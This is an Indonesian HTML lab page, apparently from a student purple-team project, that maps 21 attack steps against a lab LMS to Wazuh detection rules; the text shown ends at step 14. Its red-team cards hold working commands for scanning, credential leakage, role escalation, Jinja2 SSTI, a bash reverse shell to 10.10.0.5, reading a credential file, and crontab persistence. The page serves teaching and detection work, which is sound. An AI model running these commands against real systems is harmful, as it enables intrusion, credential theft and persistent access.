@@ -1,0 +1,637 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>05: Sudut Pandang Total (Per Langkah) — SkyLearn Lab</title>
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<div class="layout">
+  <aside>
+    <a class="brand" href="index.html"><span class="dot"></span> SKYLEARN-LAB</a>
+    <nav>
+      <a href="index.html"><span class="n">◆</span> Beranda</a>
+      <div class="nav-sep">Infrastruktur Lab</div>
+      <a href="00-arsitektur.html"><span class="n">00</span> Arsitektur &amp; Topologi</a>
+      <a href="01-infra-lms-vm.html"><span class="n">01</span> Infra — LMS VM</a>
+      <a href="02-infra-db-vm.html"><span class="n">02</span> Infra — DB VM</a>
+      <div class="nav-sep">3 Sudut Pandang</div>
+      <a href="03-redteam.html"><span class="n">03</span> Penyerang (Red Team)</a>
+      <a href="04-soc.html"><span class="n">04</span> SOC / Blue Team</a>
+      <a href="05-total.html" class="active"><span class="n">05</span> Total (Per Langkah)</a>
+      <div class="nav-sep">Distribusi Lab</div>
+      <a href="06-instalasi.html"><span class="n">06</span> Instalasi (OVA)</a>
+    </nav>
+    <div class="side-note">
+      Repo Utama Kelompok 11:<br><strong>github.com/iifianxx/skylearn-incident-demo</strong><br><br>
+      Infrastruktur + Red Team + SOC/Blue Team + Pemetaan Total (67 bukti tangkapan layar).
+    </div>
+  </aside>
+
+  <main>
+    <div class="progress">
+      <span>Total 21 steps</span>
+      <div class="bar"><i id="barFill"></i></div>
+      <span id="barText">0 / 0</span>
+    </div>
+
+    <header class="hero">
+      <div class="kicker amber">05 &middot; Sudut Pandang Total (Purple Team Per Langkah)</div>
+      <h1>Aksi Penyerang vs Deteksi SOC &mdash; Korelasi Visual 21 Langkah</h1>
+      <p>Halaman ini menggabungkan layar eksekusi penyerang dan layar deteksi Wazuh SIEM secara berdampingan pada setiap langkah (Langkah 01 s.d. 21) untuk memperlihatkan bagaimana setiap teknik serangan menghasilkan jejak telemetri spesifik serta mengapa arsitektur multi-log dibutuhkan.</p>
+    </header>
+
+    <div class="callout info">
+      <strong>Highlight Visibilitas &amp; Penutupan Blind Spot di Lab Ini:</strong>
+      <ul>
+        <li><strong>Blind Spot Body HTTP POST:</strong> Log akses Nginx standar hanya mencatat URI tanpa body JSON, sehingga eskalasi role BAC (Langkah 08) dan payload SSTI POST (Langkah 09) ditangkap melalui audit JSON <strong>WAF ModSecurity</strong> (Parent Rule <code>100011</code>).</li>
+        <li><strong>Blind Spot Penghapusan Log Lokal:</strong> Pada Langkah 21 pelaku menghapus <code>worker.log</code> dan riwayat shell di container, tetapi eksekusi perintah tersebut sudah dikirim real-time oleh <strong>Auditd &amp; Bash Trap</strong> ke Wazuh Manager (Rule <code>100706</code>).</li>
+      </ul>
+    </div>
+
+    <section id="tot-phase-01">
+      <div class="sec-head"><span class="sec-num">01</span><h2>Fase 1 — Reconnaissance &amp; Information Disclosure (Langkah 01–06)</h2></div>
+      <p class="lead">Pemindaian layanan publik, identifikasi teknologi Frappe/Jinja2, enumerasi direktori &amp; endpoint API, hingga penemuan kebocoran kredensial bawaan pada get_lms_settings (CWE-200).</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot01">
+          <div>
+            <div class="step-title">Langkah 01 &mdash; Port Scanning (Nmap) &harr; Wazuh Rule <code>100109</code></div>
+            <div class="step-sub">Fase 1 (Recon) &middot; Sumber Telemetri: Nginx Access Log, WAF ModSecurity (waf-audit.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Port Scanning (Nmap)</h3>
+              <p><strong>Tujuan:</strong> Memindai port terbuka dan versi layanan pada server target LMS</p>
+              <p><strong>Aktivitas/Command:</strong> <code>nmap -sV -sC 192.168.43.159</code></p>
+              <figure class="shot"><img src="assets/results/s01-attack-1.png" loading="lazy" alt="Red Team Step 01"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 01.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100109</span> (<code>100100, 100101, 100109</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Nginx Access Log, WAF ModSecurity (waf-audit.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Parent Rule menangkap seluruh trafik HTTP/WAF umum, sedangkan Child Rule (100109) menyaring probe HTTP dari Nmap (-sV / -sC) yang membawa User-Agent Nmap Scripting Engine maupun path uji /nmaplowercheck.</p>
+              <figure class="shot"><img src="assets/results/s01-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100109"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100109</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot02">
+          <div>
+            <div class="step-title">Langkah 02 &mdash; Technology Fingerprinting (WhatWeb) &harr; Wazuh Rule <code>100103</code></div>
+            <div class="step-sub">Fase 1 (Recon) &middot; Sumber Telemetri: Nginx Access Log, WAF ModSecurity (waf-audit.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Technology Fingerprinting (WhatWeb)</h3>
+              <p><strong>Tujuan:</strong> Mengidentifikasi teknologi web server, framework, dan header aplikasi</p>
+              <p><strong>Aktivitas/Command:</strong> <code>whatweb -v http://192.168.43.159</code></p>
+              <figure class="shot"><img src="assets/results/s02-attack-1.png" loading="lazy" alt="Red Team Step 02"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 02.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100103</span> (<code>100103</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Nginx Access Log, WAF ModSecurity (waf-audit.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Parent Rule menangkap seluruh trafik HTTP/WAF umum, sedangkan Child Rule (100103) menyaring permintaan yang membawa identitas WhatWeb/&lt;versi&gt; pada header User-Agent.</p>
+              <figure class="shot"><img src="assets/results/s02-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100103"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100103</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot03">
+          <div>
+            <div class="step-title">Langkah 03 &mdash; Web Vulnerability Scanning (Nikto) &harr; Wazuh Rule <code>100104</code></div>
+            <div class="step-sub">Fase 1 (Recon) &middot; Sumber Telemetri: Nginx Access Log, WAF ModSecurity (waf-audit.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Web Vulnerability Scanning (Nikto)</h3>
+              <p><strong>Tujuan:</strong> Memindai kerentanan web, misconfig, dan file sensitif pada server</p>
+              <p><strong>Aktivitas/Command:</strong> <code>nikto -h http://192.168.43.159</code></p>
+              <figure class="shot"><img src="assets/results/s03-attack-1.png" loading="lazy" alt="Red Team Step 03"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 03.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100104</span> (<code>100104</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Nginx Access Log, WAF ModSecurity (waf-audit.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Menurunkan Parent Rule bawaan Wazuh 31104 (common web attack) dan WAF 100011 agar ribuan probe kerentanan dari Nikto diklasifikasikan secara spesifik ke Child Rule 100104.</p>
+              <figure class="shot"><img src="assets/results/s03-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100104"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100104</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot04">
+          <div>
+            <div class="step-title">Langkah 04 &mdash; Directory Brute-Force (Gobuster) &harr; Wazuh Rule <code>100105</code></div>
+            <div class="step-sub">Fase 1 (Recon) &middot; Sumber Telemetri: Nginx Access Log (31151), WAF ModSecurity (waf-audit.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Directory Brute-Force (Gobuster)</h3>
+              <p><strong>Tujuan:</strong> Menemukan direktori dan path tersembunyi pada web LMS</p>
+              <p><strong>Aktivitas/Command:</strong> <code>gobuster dir -u http://192.168.43.159 -w /usr/share/wordlists/dirb/common.txt</code></p>
+              <figure class="shot"><img src="assets/results/s04-attack-1.png" loading="lazy" alt="Red Team Step 04"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 04.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100105</span> (<code>100105</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Nginx Access Log (31151), WAF ModSecurity (waf-audit.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Selain memeriksa User-Agent (gobuster/3.8.2) dari log Nginx/WAF, rule ini menjadikan 31151 sebagai Parent Rule agar lonjakan ratusan error 404 dari wordlist tetap tertangkap sebagai directory brute-force.</p>
+              <figure class="shot"><img src="assets/results/s04-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100105"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100105</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot05">
+          <div>
+            <div class="step-title">Langkah 05 &mdash; API Endpoint Enumeration (ffuf) &harr; Wazuh Rule <code>100106</code></div>
+            <div class="step-sub">Fase 1 (Recon) &middot; Sumber Telemetri: Nginx Access Log, WAF ModSecurity (waf-audit.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>API Endpoint Enumeration (ffuf)</h3>
+              <p><strong>Tujuan:</strong> Mengenumerasi endpoint API internal Frappe LMS yang dapat diakses</p>
+              <p><strong>Aktivitas/Command:</strong> <code>ffuf -u http://192.168.43.159/api/method/lms.lms.api.FUZZ -w lms_methods.txt</code></p>
+              <figure class="shot"><img src="assets/results/s05-attack-1.png" loading="lazy" alt="Red Team Step 05"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 05.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100106</span> (<code>100106, 100108, 100116</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Nginx Access Log, WAF ModSecurity (waf-audit.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Child Rule menyaring trafik HTTP/WAF dari aktivitas fuzzing endpoint /api/method/lms.lms.api.FUZZ yang mengirimkan User-Agent bawaan Fuzz Faster U Fool v2.1.0-dev.</p>
+              <figure class="shot"><img src="assets/results/s05-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100106"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100106</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot06">
+          <div>
+            <div class="step-title">Langkah 06 &mdash; Information Disclosure (Kebocoran Endpoint API LMS) &harr; Wazuh Rule <code>100107</code></div>
+            <div class="step-sub">Fase 1 (Recon) &middot; Sumber Telemetri: Nginx Access Log (nginx-access.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Information Disclosure (Kebocoran Endpoint API LMS)</h3>
+              <p><strong>Tujuan:</strong> Mengambil default password dan format akun mahasiswa tanpa autentikasi (CWE-200)</p>
+              <p><strong>Aktivitas/Command:</strong> <code>curl -s http://192.168.43.159/api/method/lms.lms.api.get_lms_settings</code></p>
+              <figure class="shot"><img src="assets/results/s06-attack-1.png" loading="lazy" alt="Red Team Step 06"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 06.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100107</span> (<code>100107</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Nginx Access Log (nginx-access.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Permintaan HTTP biasa yang di-decode oleh Parent Rule Nginx dinaikkan menjadi alert Level 10 oleh Child Rule karena menyasar endpoint sensitif tanpa autentikasi.</p>
+              <figure class="shot"><img src="assets/results/s06-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100107"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100107</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>    <section id="tot-phase-02">
+      <div class="sec-head"><span class="sec-num">02</span><h2>Fase 2 &amp; 3 — Initial Access via Leaked Credentials (Langkah 07)</h2></div>
+      <p class="lead">Pemanfaatan format akun mahasiswa dan default password yang bocor pada Fase 1 untuk masuk secara sah ke portal SkyLearn LMS.</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot07">
+          <div>
+            <div class="step-title">Langkah 07 &mdash; Initial Access - Login Akun Mahasiswa (Kredensial Bocor) &harr; Wazuh Rule <code>100202</code></div>
+            <div class="step-sub">Fase 3 (Delivery) &middot; Sumber Telemetri: Nginx Access Log (nginx-access.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Initial Access - Login Akun Mahasiswa (Kredensial Bocor)</h3>
+              <p><strong>Tujuan:</strong> Masuk ke portal LMS memakai kredensial default yang bocor dari Fase 1</p>
+              <p><strong>Aktivitas/Command:</strong> <code>POST http://192.168.43.159/api/method/login (adi.munawir231027@student... / Mahasiswa123!)</code></p>
+              <figure class="shot"><img src="assets/results/s07-attack-1.png" loading="lazy" alt="Red Team Step 07"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 07.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100202</span> (<code>100201, 100202</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Nginx Access Log (nginx-access.log)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Login berhasil biasa (100201) hanya bernilai Level 5 karena juga dilakukan pengguna normal, namun ketika berkorelasi dengan akses get_lms_settings sebelumnya dari IP yang sama, Child Rule 100202 langsung mengangkatnya menjadi Level 12 (Attack Chain Fase 1 ke Fase 3).</p>
+              <figure class="shot"><img src="assets/results/s07-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100202"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100202</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>    <section id="tot-phase-03">
+      <div class="sec-head"><span class="sec-num">03</span><h2>Fase 4A — Privilege Escalation: Broken Access Control (Langkah 08)</h2></div>
+      <p class="lead">Penyalahgunaan kelemahan Mass Assignment pada endpoint update_profile_settings dengan menyisipkan atribut roles untuk menaikkan hak akses akun mahasiswa menjadi Instructor (CWE-285).</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot08">
+          <div>
+            <div class="step-title">Langkah 08 &mdash; Broken Access Control / BAC (Mass Assignment &amp; Role Escalation) &harr; Wazuh Rule <code>100301</code></div>
+            <div class="step-sub">Fase 4A (BAC) &middot; Sumber Telemetri: WAF ModSecurity (10701 / 10702)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Broken Access Control / BAC (Mass Assignment &amp; Role Escalation)</h3>
+              <p><strong>Tujuan:</strong> Menaikkan hak akses akun Mahasiswa menjadi Instructor via injeksi field roles (CWE-285)</p>
+              <p><strong>Aktivitas/Command:</strong> <code>fetch(&quot;http://192.168.43.159/api/method/lms.lms.api.update_profile_settings&quot;, {method:&quot;POST&quot;, body:&#x27;{&quot;settings&quot;:&quot;{\&quot;roles\&quot;:[\&quot;Instructor\&quot;]}&quot;}&#x27;})</code></p>
+              <figure class="shot"><img src="assets/results/s08-attack-1.png" loading="lazy" alt="Red Team Step 08"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 08.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100301</span> (<code>100300, 100301</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>WAF ModSecurity (10701 / 10702)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Log akses Nginx biasa tidak menyimpan isi body JSON POST, sehingga deteksi diturunkan dari Parent Rule WAF ModSecurity (100011 — Level 0) yang memeriksa payload permintaan.</p>
+              <figure class="shot"><img src="assets/results/s08-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100301"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100301</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>    <section id="tot-phase-04">
+      <div class="sec-head"><span class="sec-num">04</span><h2>Fase 4B — Exploitation: Jinja2 SSTI pada Laporan PDF &amp; Reverse Shell (Langkah 09–10)</h2></div>
+      <p class="lead">Menggunakan hak akses Instructor untuk membuka fitur Laporan Akademik (save_report_draft &amp; generate_pdf_report) yang merender template Jinja2 tanpa sandbox (CVE-2019-8341) hingga memperoleh sesi shell interaktif pada container LMS.</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot09">
+          <div>
+            <div class="step-title">Langkah 09 &mdash; Server-Side Template Injection / SSTI (Jinja2) &harr; Wazuh Rule <code>100401</code></div>
+            <div class="step-sub">Fase 4B (SSTI) &middot; Sumber Telemetri: Nginx Access Log, WAF ModSecurity (934180 / 934200 / 10710)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Server-Side Template Injection / SSTI (Jinja2)</h3>
+              <p><strong>Tujuan:</strong> Mengeksekusi kode Python arbitrer di server melalui template Jinja2 tanpa sanitasi (CVE-2019-8341)</p>
+              <p><strong>Aktivitas/Command:</strong> <code>Payload {{7*7}} &amp; {% set x=self._TemplateReference__context...Popen(...) %} di Laporan Akademik (Generate PDF)</code></p>
+              <figure class="shot"><img src="assets/results/s09-attack-1.png" loading="lazy" alt="Red Team Step 09"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 09.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100401</span> (<code>100401, 100403</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Nginx Access Log, WAF ModSecurity (934180 / 934200 / 10710)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Menggabungkan Parent Rule Nginx (untuk payload di URL/query) dan WAF ModSecurity (untuk payload di dalam body JSON POST).</p>
+              <figure class="shot"><img src="assets/results/s09-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100401"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100401</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot10">
+          <div>
+            <div class="step-title">Langkah 10 &mdash; Reverse Shell &amp; Remote Code Execution (RCE) &harr; Wazuh Rule <code>100402</code></div>
+            <div class="step-sub">Fase 4B (RCE) &middot; Sumber Telemetri: Auditd (teks &amp; HEX), Bash Trap, Firewall Egress (LMS-EGRESS), Suricata (eve.json)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Reverse Shell &amp; Remote Code Execution (RCE)</h3>
+              <p><strong>Tujuan:</strong> Membuka sesi shell interaktif dari container LMS ke mesin penyerang (Kali)</p>
+              <p><strong>Aktivitas/Command:</strong> <code>bash -i &gt;&amp; /dev/tcp/10.10.0.5/4444 0&gt;&amp;1</code></p>
+              <figure class="shot"><img src="assets/results/s10-attack-1.png" loading="lazy" alt="Red Team Step 10"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 10.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100402</span> (<code>100402</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd (teks &amp; HEX), Bash Trap, Firewall Egress (LMS-EGRESS), Suricata (eve.json)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Child Rule menyatukan empat lapis telemetri (kernel, shell container, firewall host, dan IDS jaringan) serta menerjemahkan argumen HEX dari Parent Rule Auditd.</p>
+              <figure class="shot"><img src="assets/results/s10-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100402"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100402</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>    <section id="tot-phase-05">
+      <div class="sec-head"><span class="sec-num">05</span><h2>Fase 5 — Post-Exploitation, Credential Harvesting &amp; Persistence (Langkah 11–13)</h2></div>
+      <p class="lead">Enumerasi lingkungan internal container, pembacaan kredensial plaintext MariaDB &amp; PostgreSQL dari sites/lms.localhost/site_config.json (CWE-312), serta pemasangan persistensi jadwal crontab.</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot11">
+          <div>
+            <div class="step-title">Langkah 11 &mdash; Post-Exploitation System Enumeration (Internal Recon) &harr; Wazuh Rule <code>100501</code></div>
+            <div class="step-sub">Fase 5 (Install) &middot; Sumber Telemetri: Auditd, Bash Trap (lms-bashtrap)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Post-Exploitation System Enumeration (Internal Recon)</h3>
+              <p><strong>Tujuan:</strong> Mengetahui identitas user, hak akses, hostname, dan lingkungan container target</p>
+              <p><strong>Aktivitas/Command:</strong> <code>whoami; id; hostname; uname -a</code></p>
+              <figure class="shot"><img src="assets/results/s11-attack-1.png" loading="lazy" alt="Red Team Step 11"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 11.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100501</span> (<code>100501</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd, Bash Trap (lms-bashtrap)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Parent Rule (100012–100015) menangkap seluruh log eksekusi perintah mentah (Level 0), sedangkan Child Rule (100501) menyaring perintah berpola enumerasi pasca-eksploitasi menjadi alert Level 9.</p>
+              <figure class="shot"><img src="assets/results/s11-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100501"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100501</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot12">
+          <div>
+            <div class="step-title">Langkah 12 &mdash; Credential Harvesting (Pembacaan site_config.json) &harr; Wazuh Rule <code>100502</code></div>
+            <div class="step-sub">Fase 5 (Install) &middot; Sumber Telemetri: Auditd (teks, HEX, lms_cred), Bash Trap, Wazuh FIM (Syscheck)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Credential Harvesting (Pembacaan site_config.json)</h3>
+              <p><strong>Tujuan:</strong> Mencuri kredensial MariaDB, PostgreSQL, dan secret key dalam bentuk plaintext (CWE-312)</p>
+              <p><strong>Aktivitas/Command:</strong> <code>cat ~/frappe-bench/sites/lms.localhost/site_config.json</code></p>
+              <figure class="shot"><img src="assets/results/s12-attack-1.png" loading="lazy" alt="Red Team Step 12"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 12.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100502</span> (<code>100502</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd (teks, HEX, lms_cred), Bash Trap, Wazuh FIM (Syscheck)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Mengorelasikan pembacaan perintah (Bash Trap), akses syscall file (Auditd), dan modifikasi integritas file (FIM 550) ke dalam satu Child Rule.</p>
+              <figure class="shot"><img src="assets/results/s12-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100502"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100502</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot13">
+          <div>
+            <div class="step-title">Langkah 13 &mdash; Persistence via Crontab &harr; Wazuh Rule <code>100503</code></div>
+            <div class="step-sub">Fase 5 (Install) &middot; Sumber Telemetri: Auditd (lms_cron), Bash Trap, Wazuh FIM (Syscheck)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>Persistence via Crontab</h3>
+              <p><strong>Tujuan:</strong> Mempertahankan akses reverse shell secara otomatis setiap menit jika koneksi terputus</p>
+              <p><strong>Aktivitas/Command:</strong> <code>echo &quot;* * * * * bash -i &gt;&amp; /dev/tcp/10.10.0.5/4444 0&gt;&amp;1&quot; | crontab -</code></p>
+              <figure class="shot"><img src="assets/results/s13-attack-1.png" loading="lazy" alt="Red Team Step 13"><figcaption><strong>Layar Penyerang:</strong> eksekusi Langkah 13.</figcaption></figure>
+            </div>
+            <div class="card">
+              <div class="card-num">BLUE TEAM / SOC &middot; DETEKSI WAZUH</div>
+              <h3>Rule <span class="tag">100503</span> (<code>100503</code>)</h3>
+              <p><strong>Jalur Log:</strong> <code>Auditd (lms_cron), Bash Trap, Wazuh FIM (Syscheck)</code></p>
+              <p><strong>Mekanisme &amp; Visibilitas:</strong> Relasi Parent–Child: Baik perintah pemasangan crontab - di shell maupun penambahan file jadwal baru yang ditangkap Parent Rule FIM (554) langsung dinaikkan menjadi alert Level 13.</p>
+              <figure class="shot"><img src="assets/results/s13-wazuh-1.png" loading="lazy" alt="Wazuh Rule 100503"><figcaption><strong>Layar SOC (Wazuh Discover):</strong> alert Rule <code>100503</code>.</figcaption></figure>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>    <section id="tot-phase-06">
+      <div class="sec-head"><span class="sec-num">06</span><h2>Fase 6 — Lateral Movement &amp; Dual Database Collection (Langkah 14–15)</h2></div>
+      <p class="lead">Ekstraksi tabel akun tabUser/__Auth pada MariaDB internal diikuti pivot jaringan menuju DB-VM PostgreSQL (10.10.0.3) untuk mendump database akademik skylearn_corp (CWE-284).</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="tot14">
+          <div>
+            <div class="step-title">Langkah 14 &mdash; MariaDB Enumeration &amp; Credential Dump (tabUser / __Auth) &harr; Wazuh Rule <code>100601</code></div>
+            <div class="step-sub">Fase 6 (Lateral) &middot; Sumber Telemetri: Auditd, Bash Trap, MariaDB Audit (server_audit.log)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="cards">
+            <div class="card">
+              <div class="card-num">RED TEAM &middot; AKSI PENYERANG</div>
+              <h3>MariaDB Enumeration &amp; Credential Dump (tabUser / __Auth)</h3>
+              <p><strong>Tujuan:</strong> Mengenumerasi tabel internal Frappe serta mengambil data akun dan hash password user</p>
